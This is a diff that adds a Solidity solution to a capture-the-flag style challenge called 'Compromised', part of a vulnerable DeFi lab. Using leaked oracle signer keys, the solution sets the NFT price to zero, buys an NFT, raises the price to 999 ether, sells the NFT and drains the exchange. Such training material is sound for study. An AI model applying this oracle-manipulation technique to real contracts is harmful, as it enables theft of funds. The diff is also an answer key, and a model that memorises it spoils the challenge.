@@ -4,11 +4,11 @@ pragma solidity =0.8.25;
 
 import {Test, console} from "forge-std/Test.sol";
 import {VmSafe} from "forge-std/Vm.sol";
-
 import {TrustfulOracle} from "../../src/compromised/TrustfulOracle.sol";
 import {TrustfulOracleInitializer} from "../../src/compromised/TrustfulOracleInitializer.sol";
 import {Exchange} from "../../src/compromised/Exchange.sol";
 import {DamnValuableNFT} from "../../src/DamnValuableNFT.sol";
+import {IERC721Receiver} from "@openzeppelin/contracts/interfaces/IERC721Receiver.sol";
 
 contract CompromisedChallenge is Test {
     address deployer = makeAddr("deployer");
@@ -75,9 +75,28 @@ contract CompromisedChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_compromised() public checkSolved {
+        address or1 = vm.addr(0x7d15bba26c523683bfc3dc7dcf5d1b8a2744447597cf4da1705cf6c993063744);
+        address or2 = vm.addr(0x68bd020ad186b647a691c6a5c0c1529f21ecd09dcc45241402ac60ba377c4159);
         
+        Hacker hacker = new Hacker{value: payable(msg.sender).balance}(oracle, exchange, nft, recovery);
+        
+        vm.prank(0x188Ea627E3531Db590e6f1D71ED83628d1933088);
+        oracle.postPrice(symbols[0], 0);
+        vm.prank(0xA417D473c40a4d42BAd35f147c21eEa7973539D8);
+        oracle.postPrice(symbols[0], 0);
+        
+        uint256 nftId = hacker.buy();
+        
+        vm.prank(0x188Ea627E3531Db590e6f1D71ED83628d1933088);
+        oracle.postPrice(symbols[0], 999 ether);
+        vm.prank(0xA417D473c40a4d42BAd35f147c21eEa7973539D8);
+        oracle.postPrice(symbols[0], 999 ether);
+        
+        hacker.sell(nftId);
+        
+        hacker.recover(999 ether);
     }
-
+    
     /**
      * CHECKS SUCCESS CONDITIONS - DO NOT TOUCH
      */
@@ -93,5 +112,45 @@ contract CompromisedChallenge is Test {
 
         // NFT price didn't change
         assertEq(oracle.getMedianPrice("DVNFT"), INITIAL_NFT_PRICE);
+    }
+}
+
+contract Hacker is IERC721Receiver {
+    TrustfulOracle oracle;
+    Exchange exchange;
+    DamnValuableNFT nft;
+    address recovery;
+
+    constructor(TrustfulOracle _oracle, Exchange _exchange, DamnValuableNFT _nft, address _recovery) payable {
+        oracle = _oracle;
+        exchange = _exchange;
+        nft = _nft;
+        recovery = _recovery;
+    }
+    
+    function buy() public returns(uint256) {
+        exchange.buyOne{value: 1}();
+    }
+    
+    function sell(uint256 nftId) public {
+        nft.approve(address(exchange), nftId);
+        exchange.sellOne(nftId);
+    }
+    
+    function recover(uint256 amount) public {
+        payable(recovery).transfer(amount);
+    }
+    
+    function onERC721Received(
+        address operator,
+        address from,
+        uint256 tokenId,
+        bytes calldata data
+    ) external returns (bytes4) {
+        return this.onERC721Received.selector;
+    }
+    
+    fallback() external payable {
+        
     }
 }
